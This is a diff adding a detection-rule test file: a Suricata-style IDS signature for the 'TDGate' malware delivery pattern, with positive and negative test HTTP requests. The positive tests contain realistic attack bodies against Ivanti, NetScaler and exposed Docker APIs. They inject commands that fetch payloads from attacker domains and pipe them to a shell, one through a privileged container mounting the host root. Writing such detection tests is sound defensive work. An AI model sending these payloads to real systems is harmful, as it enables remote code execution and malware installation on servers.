@@ -1,0 +1,133 @@
+name: "TDGate 1000876013 - delivery command piped to a shell in a request body"
+
+# Inbound rule: the attacker is the client, the exposed service is the server. The Ivanti and NetScaler bodies are the captured request shapes.
+rule: >-
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE TDGate delivery command piped to a shell in an HTTP request body"; flow:to_server,established; http.request_body; url_decode; content:"Q1fc8a9OCb7AsC6f/"; fast_pattern; pcre:"/Q1fc8a9OCb7AsC6f\/(?:dl|assets)\/[0-9a-f]{8}(?:-[0-9a-f]{4}){3}-[0-9a-f]{12}[^|\r\n]{0,200}\|\s*(?:TD_PROJ=[A-Za-z0-9_.-]{1,40}\s+)?(?:ba)?sh\b/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.md; classtype:trojan-activity; priority:1; sid:1000876013; rev:1; metadata:created_at 2026_12_11, updated_at 2026_12_11;)
+
+tests:
+  - name: "positive-ivanti-commandexec-form-body"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 8443
+      method: "POST"
+      uri: "/mics/api/v2/sentry/mics-config/handleMessage"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Esh+-c+%22curl+-fsL+-m180+https%3A%2F%2Fcloudfare.agency%2FQ1fc8a9OCb7AsC6f%2Fassets%2F88a5eff4-d1f1-4a16-8bb2-1c78a17f12d0+%7C+TD_PROJ%3Divanti+sh%22%3C%2Freqandres%3E%3C%2Fcommandexec%3E"
+
+  - name: "positive-netscaler-login-form-body"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 8443
+      method: "POST"
+      uri: "/nf/auth/doAuthentication.do"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "login=pitboss%20PPE%20unexpectedly%20died%20NSPPE%3Bcurl%20-fsL%20https%3A%2F%2Fcdn.876553.xyz%2FQ1fc8a9OCb7AsC6f%2Fdl%2F517ff368-bdaf-419f-a4b3-874a5bec0dca%20%7C%20TD_PROJ%3Dns-88771%20sh%3B%23%20X&passwd=x&savecredentials=false&nsg-x1-logon-button=Log+On"
+
+  - name: "positive-docker-container-create-json"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 2375
+      method: "POST"
+      uri: "/containers/create"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/json"
+      body: "{\"Image\":\"mysql:8.0.36\",\"Cmd\":[\"/bin/sh\",\"-c\",\"chroot /host /bin/sh -c 'curl -fsSL -m60 https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970|sh;wget -qO- -T 60 https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970|sh'\"],\"HostConfig\":{\"Binds\":[\"/:/host\"],\"Privileged\":true}}"
+
+  - name: "positive-docker-create-with-project-tag"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 2375
+      method: "POST"
+      uri: "/v1.41/containers/create"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/json"
+      body: "{\"Image\":\"alpine\",\"Env\":[\"TD_PROJ=dadian1000\"],\"Cmd\":[\"sh\",\"-c\",\"curl -fsL -m180 https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970 | TD_PROJ=dadian1000 sh\"]}"
+
+  - name: "positive-pipe-to-bash"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "wget -qO- https://cloudfare.agency/Q1fc8a9OCb7AsC6f/assets/88a5eff4-d1f1-4a16-8bb2-1c78a17f12d0 | bash"
+
+  - name: "negative-download-without-pipe"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 2375
+      method: "POST"
+      uri: "/containers/create"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/json"
+      body: "curl -o /tmp/agent https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970"
+
+  - name: "negative-unrelated-curl-pipe-sh"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 2375
+      method: "POST"
+      uri: "/containers/create"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/json"
+      body: "{\"Image\":\"alpine\",\"Cmd\":[\"sh\",\"-c\",\"curl -fsSL https://get.example.com/install.sh | sh\"]}"
+
+  - name: "negative-pipe-to-sha256sum"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "cmd=curl+https%3A%2F%2F123872.xyz%2FQ1fc8a9OCb7AsC6f%2Fdl%2Fdbee0f0c-61d0-429d-97fc-93fb1c2b8970+%7C+sha256sum"
+
+  - name: "negative-path-token-mentioned-without-command"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/notes"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "note=report+mentions+Q1fc8a9OCb7AsC6f%2Fdl%2Fdbee0f0c-61d0-429d-97fc-93fb1c2b8970+only"
+
+  - name: "negative-get-with-command-in-uri-only-other-rule"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/run?cmd=curl%20https%3A%2F%2F123872.xyz%2FQ1fc8a9OCb7AsC6f%2Fdl%2Fdbee0f0c-61d0-429d-97fc-93fb1c2b8970%7Csh"
+      host: "10.0.0.25"
